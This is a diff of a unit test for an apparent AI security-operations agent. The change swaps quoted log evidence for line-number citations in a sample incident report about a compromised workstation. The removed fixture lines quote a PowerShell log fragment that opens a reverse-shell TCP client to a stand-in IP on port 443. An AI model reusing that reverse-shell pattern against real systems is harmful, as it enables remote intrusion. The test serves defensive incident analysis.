@@ -12,13 +12,11 @@ from fletch.tools import Registry, deny_all
 
 DATA = Path(__file__).resolve().parents[1] / "fletch" / "data" / "operator"
 
-REVSHELL = ("2026-11-28T15:20:11Z wks07 PowerShell EventID=4104 ScriptBlock=\"$c=New-Object "
-            "Net.Sockets.TCPClient('203.0.113.66',443)")
-CONNECT = "DestinationIp=203.0.113.66 DestinationPort=443 Initiated=true"
+REVSHELL, CONNECT = "E1:L2", "E1:L3"  # wks07_revshell.log, read first: the TCP client, and Sysmon's connection
 REPORT = """Summary: powershell.exe on wks07 held a reverse shell to 203.0.113.66 for hours, bypassing the proxy.
 Evidence:
-- [E1] "Net.Sockets.TCPClient('203.0.113.66',443)" - the script opens a raw TCP shell
-- [E1] "DestinationIp=203.0.113.66 DestinationPort=443 Initiated=true" - powershell.exe connected out
+- [E1:L2] the script opens a raw TCP shell to 203.0.113.66:443
+- [E1:L3] powershell.exe connected out
 Verdict: malicious
 Next steps:
 - [change] block 203.0.113.66 for wks07
@@ -33,11 +31,9 @@ def tools(*calls):
     return Reply("", list(calls))
 
 
-def handoff(to, cite, *quotes, i=0):
-    """Quotes are text from E1, or (id, text) pairs."""
-    items = [q if isinstance(q, tuple) else ("E1", q) for q in quotes]
-    return tools(call("handoff", i, summary=f"moving to {to}", next_skill=to, cite=cite,
-                      evidence=[{"id": rid, "quote": q, "note": "seen"} for rid, q in items]))
+def handoff(to, cite, *evidence, i=0):
+    """cite and evidence are line numbers, as the model gives them: E1:L2."""
+    return tools(call("handoff", i, summary=f"moving to {to}", next_skill=to, cite=cite, evidence=list(evidence)))
 
 
 class OperatorCase(unittest.TestCase):
